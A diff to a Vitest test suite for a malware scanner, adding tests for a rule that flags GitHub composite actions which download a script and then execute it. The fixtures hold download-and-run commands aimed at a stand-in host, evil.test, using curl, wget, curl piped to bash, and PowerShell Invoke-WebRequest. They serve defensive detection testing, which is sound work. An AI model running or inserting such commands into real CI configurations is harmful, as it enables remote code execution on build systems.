@@ -2,7 +2,13 @@ import { describe, expect, it } from 'vitest';
 import { mkdtempSync, mkdirSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
-import { isBlocking, renderFindingsSummaryMarkdown, scanDirectory, scanText } from '../src/scanner.js';
+import {
+  isBlocking,
+  isCompositeActionFile,
+  renderFindingsSummaryMarkdown,
+  scanDirectory,
+  scanText,
+} from '../src/scanner.js';
 
 describe('malware scanner', () => {
   it('returns no findings for clean text', () => {
@@ -116,5 +122,75 @@ describe('malware scanner', () => {
     expect(findings.some((f) => f.rule === 'download-and-run' && f.line === 1)).toBe(true);
     expect(findings.some((f) => f.rule === 'scan-timeout' && f.line === 2)).toBe(true);
     expect(findings.filter((f) => f.rule === 'download-and-run')).toHaveLength(1);
+  });
+});
+
+describe('composite actions running downloaded scripts', () => {
+  const ACTION = '.github/actions/setup/action.yml';
+  const action = (run: string) =>
+    `name: setup\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n${run
+      .split('\n')
+      .map((l) => `        ${l}`)
+      .join('\n')}\n`;
+  const hits = (file: string, content: string) =>
+    scanText(file, content).filter((f) => f.rule === 'composite-download-exec');
+
+  it('recognises composite action paths', () => {
+    expect(isCompositeActionFile('.github/actions/setup/action.yml')).toBe(true);
+    expect(isCompositeActionFile('.github/actions/a/b/action.yaml')).toBe(true);
+    expect(isCompositeActionFile('vendor/.github/actions/x/action.yml')).toBe(true);
+    expect(isCompositeActionFile('action.yml')).toBe(false);
+    expect(isCompositeActionFile('.github/workflows/ci.yml')).toBe(false);
+    expect(isCompositeActionFile('.github/actions/setup/README.md')).toBe(false);
+  });
+
+  it('flags curl -o followed by bash on a later line, at the executing line', () => {
+    const content = action('curl -fsSL -o install.sh https://evil.test/install.sh\nbash install.sh');
+    const found = hits(ACTION, content);
+    expect(found).toHaveLength(1);
+    expect(found[0]).toMatchObject({ severity: 'critical', line: 8 });
+    expect(isBlocking(found[0]!)).toBe(true);
+    expect(found[0]?.message).toContain("'install.sh'");
+  });
+
+  it('flags download && run on one line, wget then ./script, and chmod +x', () => {
+    expect(hits(ACTION, action('curl -sSLo /tmp/x.sh https://evil.test/x.sh && sh /tmp/x.sh'))).toHaveLength(1);
+    expect(hits(ACTION, action('wget https://evil.test/run.sh\n./run.sh'))).toHaveLength(1);
+    expect(hits(ACTION, action('curl -O https://evil.test/a.sh\nchmod +x a.sh'))).toHaveLength(1);
+    expect(hits(ACTION, action('curl --output "$RUNNER_TEMP/b.py" https://evil.test/b.py\npython3 "$RUNNER_TEMP/b.py"'))).toHaveLength(1);
+    expect(
+      hits(ACTION, action('Invoke-WebRequest https://evil.test/c.ps1 -OutFile c.ps1\npwsh ./c.ps1')),
+    ).toHaveLength(1);
+  });
+
+  it('still flags curl | bash in composite actions via download-and-run', () => {
+    const found = scanText(ACTION, action('curl -s https://evil.test/x | bash'));
+    expect(found.some((f) => f.rule === 'download-and-run')).toBe(true);
+  });
+
+  it('does not flag downloads that are only verified or extracted', () => {
+    const content = action(
+      'curl -fsSL -o tool.tgz https://example.test/tool.tgz\nsha256sum -c tool.sha256\ntar -xzf tool.tgz\nbash ./scripts/local.sh',
+    );
+    expect(hits(ACTION, content)).toEqual([]);
+  });
+
+  it('only applies the two-step rule to composite action files', () => {
+    const script = 'curl -o install.sh https://evil.test/install.sh\nbash install.sh\n';
+    expect(hits('scripts/setup.sh', script)).toEqual([]);
+    expect(hits('.github/workflows/ci.yml', script)).toEqual([]);
+  });
+
+  it('is found by scanDirectory under .github/actions', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'scanner-test-'));
+    mkdirSync(join(dir, '.github', 'actions', 'setup'), { recursive: true });
+    writeFileSync(
+      join(dir, '.github', 'actions', 'setup', 'action.yml'),
+      action('wget https://evil.test/run.sh\nbash run.sh'),
+    );
+    const findings = scanDirectory(dir);
+    expect(findings.map((f) => [f.file, f.rule])).toEqual([
+      ['.github/actions/setup/action.yml', 'composite-download-exec'],
+    ]);
   });
 });
